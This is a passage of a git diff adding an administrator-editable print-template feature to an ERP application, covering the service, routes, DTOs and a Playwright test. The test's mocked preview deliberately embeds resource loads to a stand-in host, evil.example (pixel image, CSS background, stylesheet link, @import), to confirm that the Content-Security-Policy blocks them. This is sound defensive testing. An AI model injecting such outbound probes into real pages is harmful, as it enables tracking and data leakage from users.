+     { id: "sys:worker-jobs", label: "Задачи воркера", url: "/admin/worker-jobs", keywords: "задачи воркер worker jobs фоновые background", section: "system", permission: WORKER_JOB_READ },
+     { id: "sys:maintenance", label: "Диагностика и обслуживание", url: "/admin/maintenance", icon: Gauge, keywords: "диагностика обслуживание процессы блокировки запросы регистры остатки сверка пересчёт maintenance", section: "system", permission: SYSTEM_ADMIN },
++    { id: "sys:print-templates", label: "Шаблоны печатных форм", url: "/admin/print-templates", icon: Printer, keywords: "печать печатные формы шаблоны накладная счёт html pdf print templates", section: "system", permission: SYSTEM_ADMIN },
+     { id: "sys:register-imports", label: "Загрузка регистров", url: "/registers/imports", keywords: "загрузка регистров сведений импорт файл csv xlsx register import", section: "system", permission: REGISTER_IMPORT_ANY },
+     { id: "sys:help", label: "Помощь", url: "/help", keywords: "помощь help", section: "system" },
+   ],
+diff --git a/frontend/lib/tab-utils.ts b/frontend/lib/tab-utils.ts
+index 7e900980..f6d424b3 100644
+--- a/frontend/lib/tab-utils.ts
++++ b/frontend/lib/tab-utils.ts
+@@ -17,6 +17,7 @@ const sectionLabels: Record<string, string> = {
+   "batch-modify": "Групповое изменение",
+   "event-log": "Журнал событий",
+   maintenance: "Диагностика и обслуживание",
++  "print-templates": "Шаблоны печатных форм",
+   "automation-rules": "Правила автоматизации",
+   crm: "CRM",
+   help: "Помощь",
+diff --git a/frontend/tests/print-templates.spec.ts b/frontend/tests/print-templates.spec.ts
+new file mode 100644
+index 00000000..257ab1f8
+--- /dev/null
++++ b/frontend/tests/print-templates.spec.ts
+@@ -0,0 +1,124 @@
++import { expect, test, type Page } from "@playwright/test"
++import type { PrintTemplateForm, PrintTemplateResponse } from "@/types/generated/http-contracts"
++import { commonAPIResponse, erpUser, installSession, json } from "./helpers"
++
++// The administrator replaces the page of a print form with a template of
++// their own. The page a template prints keeps the content security policy in
++// its own head, which a srcdoc frame obeys where the response's header does
++// not reach: nothing in it may load from the network.
++const admin = { ...erpUser, isAdmin: true }
++const csp = "default-src 'none'; style-src 'unsafe-inline'; img-src data:; font-src data:; form-action 'none'; base-uri 'none'"
++const defaultBody = `{{template "styles"}}\n<div class="page">\n  {{template "table_form" .}}\n</div>\n`
++
++const form = (over: Partial<PrintTemplateForm> = {}): PrintTemplateForm => ({
++  entityKey: "goods_issue", entityLabel: "Расходная накладная", formName: "standard", label: "Расходная накладная",
++  paperSize: "A4", customized: false, version: 0, updatedBy: null, updatedAt: null, ...over,
++})
++
++async function open(page: Page) {
++  const calls: { method: string; path: string; body: string | null }[] = []
++  let current: PrintTemplateResponse = { form: form(), body: defaultBody }
++  let conflict = false
++  await installSession(page, admin)
++  await page.route("**/api/v1/**", (route) => {
++    const request = route.request()
++    const url = new URL(request.url())
++    const path = url.pathname.replace("/api/v1", "")
++    if (path.startsWith("/system/print-templates")) calls.push({ method: request.method(), path, body: request.postData() })
++    if (path === "/system/print-templates") {
++      return json(route, { items: [current.form, form({ entityKey: "customer_order", entityLabel: "Заказ покупателя", label: "Заказ покупателя" })] })
++    }
++    if (path === "/system/print-templates/goods_issue/standard" && request.method() === "GET") return json(route, current)
++    if (path === "/system/print-templates/goods_issue/standard" && request.method() === "PUT") {
++      if (conflict) return json(route, { code: "CONFLICT", message: "Шаблон формы «Расходная накладная» уже изменили. Откройте его заново" }, 409)
++      const body = request.postDataJSON() as { body: string }
++      current = { form: form({ customized: true, version: current.form.version + 1, updatedAt: "2026-12-21T10:00:00Z" }), body: body.body }
++      return json(route, current)
++    }
++    if (path === "/system/print-templates/goods_issue/standard/reset") {
++      current = { form: form(), body: defaultBody }
++      return json(route, current)
++    }
++    if (path === "/system/print-templates/goods_issue/standard/preview") {
++      // What the server writes: its head with the policy, then the body. The
++      // body tries every way out a template could have.
++      return json(route, { html: `<!DOCTYPE html><html lang="ru"><head><meta charset="utf-8"><meta http-equiv="Content-Security-Policy" content="${csp}"><title>Расходная накладная</title></head><body>`
++        + `<p class="own">Своя накладная</p><img src="https://evil.example/pixel.png"><div style="background:url(https://evil.example/bg.png);height:10px"></div>`
++        + `<link rel="stylesheet" href="https://evil.example/s.css"><style>@import url("https://evil.example/i.css");</style></body></html>` })
++    }
++    return json(route, commonAPIResponse(url.pathname, admin) ?? [])
++  })
++  // A request out that the browser lets through reaches this route; one the
++  // policy of the page stops fails with "csp" before any network.
++  const external: string[] = []
++  const blocked: string[] = []
++  await page.route("https://evil.example/**", (route) => { external.push(route.request().url()); return route.abort() })
++  page.on("requestfailed", (request) => { if (request.failure()?.errorText === "csp") blocked.push(new URL(request.url()).pathname) })
++  await page.goto("/admin/print-templates")
++  return { calls, external, blocked, setConflict: (v: boolean) => { conflict = v } }
++}
++
++test("the administrator edits a form's template, sees it without a request out and saves it over its version", async ({ page }) => {
++  const { calls, external, blocked, setConflict } = await open(page)
++  const list = page.getByRole("list", { name: "Печатные формы" })
++  await expect(list.getByRole("button")).toHaveCount(2)
++  await list.getByRole("button", { name: /Расходная накладная/ }).click()
++
++  const editor = page.getByLabel("Шаблон (Go html/template)")
++  await expect(editor).toHaveValue(defaultBody)
++  await expect(page.getByRole("button", { name: "Сохранить шаблон" })).toBeDisabled()
++  await editor.fill(`<p class="own">{{.FormLabel}}</p>`)
++
++  await editor.press("Control+Enter")
++  const frame = page.frameLocator('iframe[title="Предпросмотр печатной формы"]')
++  await expect(frame.locator("p.own")).toHaveText("Своя накладная")
++  await expect(page.locator('iframe[title="Предпросмотр печатной формы"]')).toHaveAttribute("sandbox", "")
++  expect(JSON.parse(calls.find((c) => c.path.endsWith("/preview"))!.body!)).toEqual({ body: `<p class="own">{{.FormLabel}}</p>`, documentId: null })
++  await expect.poll(() => [...blocked].sort()).toEqual(["/bg.png", "/i.css", "/pixel.png", "/s.css"])
++  expect(external, "the page of a template loads nothing from outside").toEqual([])
++
++  await page.getByLabel("Документ для предпросмотра").fill("01a29808-33fe-754f-bfb8-17ac7519ef98")
++  await page.getByRole("button", { name: "Показать на документе" }).click()
++  await expect.poll(() => calls.filter((c) => c.path.endsWith("/preview")).length).toBe(2)
++  expect(JSON.parse(calls.filter((c) => c.path.endsWith("/preview"))[1].body!).documentId).toBe("01a29808-33fe-754f-bfb8-17ac7519ef98")
++
++  await page.getByRole("button", { name: "Сохранить шаблон" }).click()
++  await expect(page.getByText("Свой шаблон, версия 1")).toBeVisible()
++  expect(JSON.parse(calls.find((c) => c.method === "PUT")!.body!)).toEqual({ body: `<p class="own">{{.FormLabel}}</p>`, version: 0 })
++  await expect(list.getByRole("button", { name: /Расходная накладная/ })).toContainText("Свой шаблон")
++
++  setConflict(true)
++  await editor.fill(`<p>{{.FormLabel}}</p>`)
++  await page.getByRole("button", { name: "Сохранить шаблон" }).click()
++  await expect(page.getByRole("alert").filter({ hasText: "уже изменили" })).toBeVisible()
++  expect(JSON.parse(calls.filter((c) => c.method === "PUT")[1].body!).version).toBe(1)
++})
++
++test("resetting asks first and brings the built-in page back", async ({ page }) => {
++  const { calls } = await open(page)
++  await page.getByRole("list", { name: "Печатные формы" }).getByRole("button", { name: /Расходная накладная/ }).click()
++  const editor = page.getByLabel("Шаблон (Go html/template)")
++  await editor.fill(`<p>{{.FormLabel}}</p>`)
++  await page.getByRole("button", { name: "Сохранить шаблон" }).click()
++  await expect(page.getByText("Свой шаблон, версия 1")).toBeVisible()
++
++  await page.getByRole("button", { name: "Вернуть стандартный" }).click()
++  const dialog = page.getByRole("alertdialog")
++  await expect(dialog).toContainText("все пользователи будут печатать её по стандартному шаблону")
++  await dialog.getByRole("button", { name: "Отмена" }).click()
++  await expect(dialog).toBeHidden()
++  expect(calls.some((c) => c.path.endsWith("/reset"))).toBe(false)
++
++  await page.getByRole("button", { name: "Вернуть стандартный" }).click()
++  await page.getByRole("alertdialog").getByRole("button", { name: "Вернуть стандартный" }).click()
++  await expect(page.getByRole("region", { name: "Шаблон формы" }).getByText("Печатается по стандартному шаблону")).toBeVisible()
++  await expect(editor).toHaveValue(defaultBody)
++  expect(JSON.parse(calls.find((c) => c.path.endsWith("/reset"))!.body!)).toEqual({ version: 1 })
++})
++
++test("a granted system:admin without the administrator's role is told who edits templates", async ({ page }) => {
++  await installSession(page, { ...erpUser, isAdmin: false })
++  await page.route("**/api/v1/**", (route) => json(route, commonAPIResponse(new URL(route.request().url()).pathname, erpUser) ?? []))
++  await page.goto("/admin/print-templates")
++  await expect(page.getByText(/меняет администратор системы|Нет доступа/)).toBeVisible()
++})
+diff --git a/frontend/types/generated/http-contracts.ts b/frontend/types/generated/http-contracts.ts
+index 4532925a..77aa838e 100644
+--- a/frontend/types/generated/http-contracts.ts
++++ b/frontend/types/generated/http-contracts.ts
+@@ -1742,6 +1742,15 @@ export type PostgresRefDisplay = {
+   "code"?: string
+ }
+ 
++export type PreviewPrintTemplateRequest = {
++  "body": string
++  "documentId"?: string | null
++}
++
++export type PreviewPrintTemplateResponse = {
++  "html": string
++}
++
+ export type PreviewResponse = {
+   "entityType": string
+   "entityKey": string
+@@ -1755,6 +1764,27 @@ export type PreviewResponse = {
+ 
+ export type PrintFormsResponse = Array<PrintingPrintFormSummary>
+ 
++export type PrintTemplateForm = {
++  "entityKey": string
++  "entityLabel": string
++  "formName": string
++  "label": string
++  "paperSize": string
++  "customized": boolean
++  "version": number
++  "updatedBy": string | null
++  "updatedAt": string | null
++}
++
++export type PrintTemplateListResponse = {
++  "items": Array<PrintTemplateForm>
++}
++
++export type PrintTemplateResponse = {
++  "form": PrintTemplateForm
++  "body": string
++}
++
+ export type PrintingPrintFormSummary = {
+   "name": string
+   "label": string
+@@ -2002,6 +2032,10 @@ export type ReportMetadataResponse = {
+   "drillDown"?: ContractReportDrillDown
+ }
+ 
++export type ResetPrintTemplateRequest = {
++  "version"?: number
++}
++
+ export type ResolveRefsRequest = {
+   "refs": Array<DomainRefResolveRequestInput>
+ }
+@@ -2038,6 +2072,11 @@ export type RoleResponse = {
+   "userCount"?: number
+ }
+ 
++export type SavePrintTemplateRequest = {
++  "body": string
++  "version"?: number
++}
++
+ export type SearchPreviewField = {
+   "label": string
+   "value": string
+diff --git a/internal/application/printtemplates/service.go b/internal/application/printtemplates/service.go
+new file mode 100644
+index 00000000..7922c0db
+--- /dev/null
++++ b/internal/application/printtemplates/service.go
+@@ -0,0 +1,199 @@
++// Package printtemplates lets a tenant's administrator replace the page of a
++// registered print form with a template of their own, check it on a sample
++// or on a real document, and return to the built-in page.
++package printtemplates
++
++import (
++	"context"
++	"errors"
++	"fmt"
++	"time"
++
++	"github.com/alex-bogatiuk/metapus/internal/core/apperror"
++	appctx "github.com/alex-bogatiuk/metapus/internal/core/context"
++	"github.com/alex-bogatiuk/metapus/internal/core/id"
++	"github.com/alex-bogatiuk/metapus/internal/core/tx"
++	"github.com/alex-bogatiuk/metapus/internal/domain/eventlog"
++	"github.com/alex-bogatiuk/metapus/internal/domain/printing"
++)
++
++// Renderer checks and runs a tenant's template.
++type Renderer interface {
++	ValidateCustom(body string) error
++	RenderCustom(body string, data *printing.PrintData) ([]byte, error)
++	// Sample is a filled form for a preview without a document.
++	Sample(label string) *printing.PrintData
++}
++
++// Form is a registered print form and the tenant's template of it, if any.
++type Form struct {
++	EntityKey   string
++	EntityLabel string
++	Name        string
++	Label       string
++	PaperSize   string
++	Customized  bool
++	Version     int
++	UpdatedBy   *id.ID
++	UpdatedAt   *time.Time
++}
++
++// Service manages the templates. Each save and reset is one transaction with
++// its record in the event log: without the record there is no change.
++type Service struct {
++	forms       *printing.PrintFormRegistry
++	store       printing.TemplateOverrideStore
++	txm         tx.Manager
++	events      eventlog.Writer
++	render      Renderer
++	labels      func(entityKey string) string
++	defaultBody string
++}
++
++// New creates the service. labels names a document type for people;
++// defaultBody is the built-in page written as a template.
++func New(forms *printing.PrintFormRegistry, store printing.TemplateOverrideStore, txm tx.Manager, events eventlog.Writer, render Renderer, labels func(string) string, defaultBody string) *Service {
++	return &Service{forms: forms, store: store, txm: txm, events: events, render: render, labels: labels, defaultBody: defaultBody}
++}
++
++// List returns every registered form with the tenant's template state.
++func (s *Service) List(ctx context.Context) ([]Form, error) {
++	stored, err := s.store.List(ctx)
++	if err != nil {
++		return nil, err
++	}
++	byForm := make(map[string]printing.TemplateOverride, len(stored))
++	for _, t := range stored {
++		byForm[t.EntityKey+"/"+t.FormName] = t
++	}
++	registered := s.forms.All()
++	out := make([]Form, 0, len(registered))
++	for _, r := range registered {
++		form := Form{EntityKey: r.DocType, EntityLabel: s.labels(r.DocType), Name: r.Def.Name, Label: r.Def.Label, PaperSize: r.Def.PaperSize}
++		if t, ok := byForm[r.DocType+"/"+r.Def.Name]; ok {
++			form.Customized, form.Version, form.UpdatedBy = true, t.Version, t.UpdatedBy
++			at := t.UpdatedAt
++			form.UpdatedAt = &at
++		}
++		out = append(out, form)
++	}
++	return out, nil
++}
++
++// Get returns a form and the text to edit: the tenant's template, or the
++// built-in page written as one.
++func (s *Service) Get(ctx context.Context, entityKey, formName string) (Form, string, error) {
++	def, err := s.form(entityKey, formName)
++	if err != nil {
++		return Form{}, "", err
++	}
++	form := Form{EntityKey: entityKey, EntityLabel: s.labels(entityKey), Name: def.Name, Label: def.Label, PaperSize: def.PaperSize}
++	t, err := s.store.Get(ctx, entityKey, formName)
++	if err != nil {
++		return Form{}, "", err
++	}
++	if t == nil {
++		return form, s.defaultBody, nil
++	}
++	form.Customized, form.Version, form.UpdatedBy = true, t.Version, t.UpdatedBy
++	at := t.UpdatedAt
++	form.UpdatedAt = &at
++	return form, t.Body, nil
++}
++
++// Save checks the template and stores it in place of version expected (0 when
++// the form has none yet). It returns the new version.
++func (s *Service) Save(ctx context.Context, entityKey, formName, body string, expected int, clientIP string) (int, error) {
++	def, err := s.form(entityKey, formName)
++	if err != nil {
++		return 0, err
++	}
++	if err := s.render.ValidateCustom(body); err != nil {
++		return 0, err
++	}
++	var userID *id.ID
++	if raw := appctx.GetUserID(ctx); raw != "" {
++		if parsed, err := id.Parse(raw); err == nil {
++			userID = &parsed
++		}
++	}
++	var version int
++	err = s.txm.RunInTransaction(ctx, func(ctx context.Context) error {
++		var err error
++		version, err = s.store.Save(ctx, printing.TemplateOverride{EntityKey: entityKey, FormName: formName, Body: body, UpdatedBy: userID}, expected)
++		if err != nil {
++			return err
++		}
++		return s.record(ctx, entityKey, def, clientIP, fmt.Sprintf("Изменён шаблон печатной формы «%s» (%s)", def.Label, s.labels(entityKey)),
++			map[string]any{"formName": formName, "version": version, "bytes": len(body)})
++	})
++	if err != nil {
++		return 0, changed(err, def)
++	}
++	return version, nil
++}
++
++// Reset removes the tenant's template of version expected: the form prints
++// the built-in page again.
++func (s *Service) Reset(ctx context.Context, entityKey, formName string, expected int, clientIP string) error {
++	def, err := s.form(entityKey, formName)
++	if err != nil {
++		return err
++	}
++	err = s.txm.RunInTransaction(ctx, func(ctx context.Context) error {
++		if err := s.store.Delete(ctx, entityKey, formName, expected); err != nil {
++			return err
++		}
++		return s.record(ctx, entityKey, def, clientIP, fmt.Sprintf("Печатная форма «%s» (%s) возвращена к стандартному шаблону", def.Label, s.labels(entityKey)),
++			map[string]any{"formName": formName, "version": expected})
++	})
++	return changed(err, def)
++}
++
++// Preview runs a template that is not saved yet on a real document, read with
++// the caller's rights, or on a sample form when documentID is nil.
++func (s *Service) Preview(ctx context.Context, entityKey, formName, body string, documentID *id.ID) ([]byte, error) {
++	def, err := s.form(entityKey, formName)
++	if err != nil {
++		return nil, err
++	}
++	data := (*printing.PrintData)(nil)
++	if documentID != nil {
++		source, ok := s.forms.Source(entityKey)
++		if !ok {
++			return nil, apperror.NewNotFound("print data", entityKey)
++		}
++		if data, err = source(ctx, *documentID); err != nil {
++			return nil, err
++		}
++	}
++	if data == nil {
++		data = s.render.Sample(def.Label)
++	}
++	if data.FormLabel == "" {
++		data.FormLabel = def.Label
++	}
++	return s.render.RenderCustom(body, data)
++}
++
++func (s *Service) form(entityKey, formName string) (printing.PrintFormDef, error) {
++	def, ok := s.forms.GetForm(entityKey, formName)
++	if !ok || formName == "" {
++		return printing.PrintFormDef{}, apperror.NewNotFound("печатная форма", entityKey+"/"+formName)
++	}
++	return def, nil
++}
++
++func (s *Service) record(ctx context.Context, entityKey string, def printing.PrintFormDef, clientIP, message string, details map[string]any) error {
++	return s.events.Write(ctx, eventlog.Event{
++		Category: eventlog.CategorySystem, Severity: eventlog.SeverityWarning, EventType: eventlog.EventSystemPrintTemplateChanged,
++		ClientIP: clientIP, EntityType: entityKey, Message: message, Details: details,
++	})
++}
++
++func changed(err error, def printing.PrintFormDef) error {
++	if errors.Is(err, printing.ErrTemplateChanged) {
++		return apperror.NewConflict(fmt.Sprintf("Шаблон формы «%s» уже изменили. Откройте его заново", def.Label)).WithCause(err)
++	}
++	return err
++}
+diff --git a/internal/core/version/version.go b/internal/core/version/version.go
+index 2f57f1ba..9bf68f95 100644
+--- a/internal/core/version/version.go
++++ b/internal/core/version/version.go
+@@ -8,7 +8,7 @@ package version
+ // migration (db/migrations). A configuration's migrations (db/configuration/
+ // <name>) and the extension modules' have version histories of their own and
+ // do not move it; version_test.go guards drift.
+-const ExpectedSchemaVersion = 11
++const ExpectedSchemaVersion = 12
+ 
+ // CompatibleSchema returns true when the tenant's platform schema is at the
+ // expected version. Compatibility requires an exact match.
+diff --git a/internal/domain/eventlog/types.go b/internal/domain/eventlog/types.go
+index ad7d6522..8081c169 100644
+--- a/internal/domain/eventlog/types.go
++++ b/internal/domain/eventlog/types.go
+@@ -108,14 +108,15 @@ const (
+ 
+ // System events
+ const (
+-	EventSystemOptionChanged   EventType = "system.option_changed"
+-	EventSystemMigration       EventType = "system.migration"
+-	EventSystemPanic           EventType = "system.panic"
+-	EventSystemStartup         EventType = "system.startup"
+-	EventSystemShutdown        EventType = "system.shutdown"
+-	EventSystemQueryCancelled  EventType = "system.query_cancelled"
+-	EventSystemBalancesRebuilt EventType = "system.balances_rebuilt"
+-	EventSystemTablesAnalyzed  EventType = "system.tables_analyzed"
++	EventSystemOptionChanged        EventType = "system.option_changed"
++	EventSystemMigration            EventType = "system.migration"
++	EventSystemPanic                EventType = "system.panic"
++	EventSystemStartup              EventType = "system.startup"
++	EventSystemShutdown             EventType = "system.shutdown"
++	EventSystemQueryCancelled       EventType = "system.query_cancelled"
++	EventSystemBalancesRebuilt      EventType = "system.balances_rebuilt"
++	EventSystemTablesAnalyzed       EventType = "system.tables_analyzed"
++	EventSystemPrintTemplateChanged EventType = "system.print_template_changed"
+ )
+ 
+ // ---------------------------------------------------------------------------
+diff --git a/internal/domain/printing/override.go b/internal/domain/printing/override.go
+new file mode 100644
+index 00000000..d58caf4c
+--- /dev/null
++++ b/internal/domain/printing/override.go
+@@ -0,0 +1,43 @@
++package printing
++
++import (
++	"context"
++	"errors"
++	"time"
++
++	"github.com/alex-bogatiuk/metapus/internal/core/id"
++)
++
++// TemplateOverride is a tenant's own template of a registered print form. It
++// replaces the built-in page in HTML and PDF; DOCX keeps the prepared table.
++// Removing it brings the built-in template back.
++type TemplateOverride struct {
++	EntityKey string
++	FormName  string
++	Body      string
++	// Version grows with every save; a save names the version it replaces.
++	Version   int
++	UpdatedBy *id.ID
++	UpdatedAt time.Time
++}
++
++// ErrTemplateChanged means someone saved or removed the template since it
++// was read.
++var ErrTemplateChanged = errors.New("print template changed since it was read")
++
++// TemplateOverrides finds the tenant's template of a form while printing.
++type TemplateOverrides interface {
++	// Get returns nil when the form has no template of the tenant.
++	Get(ctx context.Context, entityKey, formName string) (*TemplateOverride, error)
++}
++
++// TemplateOverrideStore keeps the tenant's templates of print forms.
++type TemplateOverrideStore interface {
++	TemplateOverrides
++	List(ctx context.Context) ([]TemplateOverride, error)
++	// Save writes the template if the stored version is still expected (0 for
++	// none) and returns the version written; otherwise ErrTemplateChanged.
++	Save(ctx context.Context, override TemplateOverride, expected int) (int, error)
++	// Delete removes the template if the stored version is still expected.
++	Delete(ctx context.Context, entityKey, formName string, expected int) error
++}
+diff --git a/internal/domain/printing/registry.go b/internal/domain/printing/registry.go
+index 11f8e42b..4372564d 100644
+--- a/internal/domain/printing/registry.go
++++ b/internal/domain/printing/registry.go
+@@ -4,8 +4,12 @@
+ package printing
+ 
+ import (
++	"cmp"
++	"context"
+ 	"slices"
+ 	"sync"
++
++	"github.com/alex-bogatiuk/metapus/internal/core/id"
+ )
+ 
+ // PrintFormCategory distinguishes between built-in and custom print forms.
+@@ -42,8 +46,32 @@ const TableTemplate = "table.gohtml"
+ // PrintFormRegistry stores available print forms per document type.
+ // Follows the same Abstract Factory pattern as catalogFactories / documentFactories.
+ type PrintFormRegistry struct {
+-	mu    sync.RWMutex
+-	forms map[string][]PrintFormDef // docType → []PrintFormDef (ordered, first = default)
++	mu      sync.RWMutex
++	forms   map[string][]PrintFormDef // docType → []PrintFormDef (ordered, first = default)
++	sources map[string]PrintDataSource
++}
++
++// PrintDataSource fills a form of one document for whoever asks, with the
++// same rights as printing it: read access, row and field policies.
++type PrintDataSource func(ctx context.Context, docID id.ID) (*PrintData, error)
++
++// SetSource names how the forms of a document type get their data; the
++// administrator's preview of a template on a real document uses it.
++func (r *PrintFormRegistry) SetSource(docType string, source PrintDataSource) {
++	r.mu.Lock()
++	defer r.mu.Unlock()
++	if r.sources == nil {
++		r.sources = make(map[string]PrintDataSource)
++	}
++	r.sources[docType] = source
++}
++
++// Source returns how the forms of docType get their data.
++func (r *PrintFormRegistry) Source(docType string) (PrintDataSource, bool) {
++	r.mu.RLock()
++	defer r.mu.RUnlock()
++	source, ok := r.sources[docType]
++	return source, ok
+ }
+ 
+ // NewPrintFormRegistry creates an empty registry. Document registrations
+@@ -107,3 +135,25 @@ func (r *PrintFormRegistry) ListForms(docType string) []PrintFormSummary {
+ 	}
+ 	return out
+ }
++
++// RegisteredForm is a print form with the document type it prints.
++type RegisteredForm struct {
++	DocType string
++	Def     PrintFormDef
++}
++
++// All returns every registered form, by document type and display order.
++func (r *PrintFormRegistry) All() []RegisteredForm {
++	r.mu.RLock()
++	defer r.mu.RUnlock()
++	var out []RegisteredForm
++	for docType, forms := range r.forms {
++		for _, f := range forms {
++			out = append(out, RegisteredForm{DocType: docType, Def: f})
++		}
++	}
++	slices.SortStableFunc(out, func(a, b RegisteredForm) int {
++		return cmp.Or(cmp.Compare(a.DocType, b.DocType), cmp.Compare(a.Def.SortOrder, b.Def.SortOrder), cmp.Compare(a.Def.Name, b.Def.Name))
++	})
++	return out
++}
+diff --git a/internal/infrastructure/http/contracts/system.go b/internal/infrastructure/http/contracts/system.go
+index a751b048..720e0983 100644
+--- a/internal/infrastructure/http/contracts/system.go
++++ b/internal/infrastructure/http/contracts/system.go
+@@ -41,6 +41,13 @@ func systemContracts() []Contract {
+ 		Response[accumulation.IntegrityCheckResult]("RegisterIntegrityCheckResponse"),
+ 		Response[accumulation.RebuildBalancesResult]("RebuildRegisterBalancesResponse"),
+ 		Response[accumulation.AnalyzeResult]("AnalyzeRegistersResponse"),
++		Response[dto.PrintTemplateForm]("PrintTemplateForm"),
++		Response[dto.PrintTemplateListResponse]("PrintTemplateListResponse"),
++		Response[dto.PrintTemplateResponse]("PrintTemplateResponse"),
++		Request[dto.SavePrintTemplateRequest]("SavePrintTemplateRequest"),
++		Request[dto.ResetPrintTemplateRequest]("ResetPrintTemplateRequest"),
++		Request[dto.PreviewPrintTemplateRequest]("PreviewPrintTemplateRequest"),
++		Response[dto.PreviewPrintTemplateResponse]("PreviewPrintTemplateResponse"),
+ 		Request[compiler.DrillDownRequest]("ReportDrillDownRequest"),
+ 		Response[compiler.DrillDownResponse]("ReportDrillDownResponse"),
+ 	}
+@@ -71,6 +78,11 @@ func systemRoutes() []RouteContract {
+ 	add("GET", "/system/diagnostics/registers/integrity", "", "RegisterIntegrityCheckResponse")
+ 	add("POST", "/system/diagnostics/registers/:key/rebuild", "", "RebuildRegisterBalancesResponse")
+ 	add("POST", "/system/diagnostics/registers/analyze", "", "AnalyzeRegistersResponse")
++	add("GET", "/system/print-templates", "", "PrintTemplateListResponse")
++	add("GET", "/system/print-templates/:entityKey/:formName", "", "PrintTemplateResponse")
++	add("PUT", "/system/print-templates/:entityKey/:formName", "SavePrintTemplateRequest", "PrintTemplateResponse")
++	add("POST", "/system/print-templates/:entityKey/:formName/reset", "ResetPrintTemplateRequest", "PrintTemplateResponse")
++	add("POST", "/system/print-templates/:entityKey/:formName/preview", "PreviewPrintTemplateRequest", "PreviewPrintTemplateResponse")
+ 	add("GET", "/system/notifications", "", "NotificationListResponse")
+ 	add("PUT", "/system/notifications/mark-all-read", "", "")
+ 	add("PUT", "/system/notifications/:id/read", "", "")
+diff --git a/internal/infrastructure/http/v1/auto_print.go b/internal/infrastructure/http/v1/auto_print.go
+new file mode 100644
+index 00000000..ee67651d
+--- /dev/null
++++ b/internal/infrastructure/http/v1/auto_print.go
+@@ -0,0 +1,50 @@
++package v1
++
++import (
++	"context"
++
++	"github.com/gin-gonic/gin"
++
++	"github.com/alex-bogatiuk/metapus/internal/core/entity"
++	"github.com/alex-bogatiuk/metapus/internal/core/security"
++	"github.com/alex-bogatiuk/metapus/internal/domain"
++	"github.com/alex-bogatiuk/metapus/internal/domain/printing"
++	"github.com/alex-bogatiuk/metapus/internal/infrastructure/http/v1/handlers"
++)
++
++// PrintDataBuilder fills a print form from the read projection of a document:
++// fields the reader may not see are zero in doc, and policy tells them from a
++// real zero. Referenced entities are read through readaccess, never directly.
++type PrintDataBuilder[PT any] func(ctx context.Context, doc PT, policy *security.FieldPolicy) (*printing.PrintData, error)
++
++type autoPrint[PT any] struct {
++	forms []printing.PrintFormDef
++	build PrintDataBuilder[PT]
++}
++
++// Print gives the document print forms: the first form is the default, build
++// fills each of them. The document then has print routes, the print button
++// on its form, and the forms take a tenant's own template.
++func (r *AutoDocument[T, PT]) Print(build PrintDataBuilder[PT], forms ...printing.PrintFormDef) *AutoDocument[T, PT] {
++	r.print = autoPrint[PT]{forms: forms, build: build}
++	return r
++}
++
++// PrintForms declares the forms to the print registry (PrintFormsProvider).
++func (r *AutoDocument[T, PT]) PrintForms() []printing.PrintFormDef { return r.print.forms }
++
++type printRoutes interface {
++	Print(*gin.Context)
++	ListPrintForms(*gin.Context)
++}
++
++func (r *AutoDocument[T, PT]) printHandler(deps DocumentDeps, def entity.Definition, service domain.DocumentService[PT]) printRoutes {
++	return handlers.NewDocumentPrintHandler(deps.BaseHandler, handlers.DocumentPrintHandlerConfig[PT]{
++		Service: service, EntityName: def.Key, DocType: def.Key,
++		Registry: deps.PrintRegistry, Renderer: deps.PrintRenderer, PDFRenderer: deps.PDFRenderer,
++		BuildPrintData: r.print.build,
++	})
++}
++
++func (h autoDocumentHandler[PT, C, U]) Print(c *gin.Context)          { h.print.Print(c) }
++func (h autoDocumentHandler[PT, C, U]) ListPrintForms(c *gin.Context) { h.print.ListPrintForms(c) }
+diff --git a/internal/infrastructure/http/v1/auto_registration.go b/internal/infrastructure/http/v1/auto_registration.go
+index 80ddfc9c..17f5e028 100644
+--- a/internal/infrastructure/http/v1/auto_registration.go
++++ b/internal/infrastructure/http/v1/auto_registration.go
+@@ -197,6 +197,7 @@ type AutoDocument[T entity.DefinitionProvider, PT documentModel[T]] struct {
+ 	presentation metadata.Presentation
+ 	configure    []func(*domain.BaseDocumentService[PT])
+ 	reader       atomic.Pointer[basisReader]
++	print        autoPrint[PT]
+ }
+ 
+ // Document declares a document from its model T, which embeds entity.Document
+@@ -226,7 +227,9 @@ func (r *AutoDocument[T, PT]) Option(opt *options.Option) *AutoDocument[T, PT] {
+ 
+ func (r *AutoDocument[T, PT]) EntityPresentation() metadata.Presentation { return r.presentation }
+ func (r *AutoDocument[T, PT]) DocumentCapabilities() metadata.DocumentCapabilities {
+-	return autoDocumentCapabilities
++	caps := autoDocumentCapabilities
++	caps.PrintForms = len(r.print.forms) > 0
++	return caps
+ }
+ 
+ func (r *AutoDocument[T, PT]) HTTPContracts() spec.Bundle {
+@@ -339,7 +342,10 @@ func (r *AutoDocument[T, PT]) Build(deps DocumentDeps) DocumentRouteHandler {
+ 	if def.Sequence.Restores != "" {
+ 		wrapped.sequence = sequenceStateHandler(def, service.GetByID)
+ 	}
+-	if len(wrapped.routes) == 0 && wrapped.statusHistory == nil && wrapped.sequence == nil {
++	if len(r.print.forms) > 0 {
++		wrapped.print = r.printHandler(deps, def, decorated)
++	}
++	if len(wrapped.routes) == 0 && wrapped.statusHistory == nil && wrapped.sequence == nil && wrapped.print == nil {
+ 		return handler
+ 	}
+ 	return wrapped
+diff --git a/internal/infrastructure/http/v1/basis.go b/internal/infrastructure/http/v1/basis.go
+index 2188b6a9..85e70733 100644
+--- a/internal/infrastructure/http/v1/basis.go
++++ b/internal/infrastructure/http/v1/basis.go
+@@ -186,6 +186,7 @@ type autoDocumentHandler[PT, C, U any] struct {
+ 	routes        []BasisRoute
+ 	statusHistory gin.HandlerFunc
+ 	sequence      gin.HandlerFunc
++	print         printRoutes
+ }
+ 
+ func (h autoDocumentHandler[PT, C, U]) BasisRoutes() []BasisRoute { return h.routes }
+diff --git a/internal/infrastructure/http/v1/dto/print_templates.go b/internal/infrastructure/http/v1/dto/print_templates.go
+new file mode 100644
+index 00000000..b1ee51fe
+--- /dev/null
++++ b/internal/infrastructure/http/v1/dto/print_templates.go
+@@ -0,0 +1,53 @@
++package dto
++
++import "time"
++
++// PrintTemplateForm is a registered print form and the tenant's template state.
++type PrintTemplateForm struct {
++	EntityKey   string `json:"entityKey"`
++	EntityLabel string `json:"entityLabel"`
++	FormName    string `json:"formName"`
++	Label       string `json:"label"`
++	PaperSize   string `json:"paperSize"`
++	// Customized is true when the tenant prints the form with its own template.
++	Customized bool `json:"customized"`
++	// Version of the tenant's template; 0 without one. A save or reset names it.
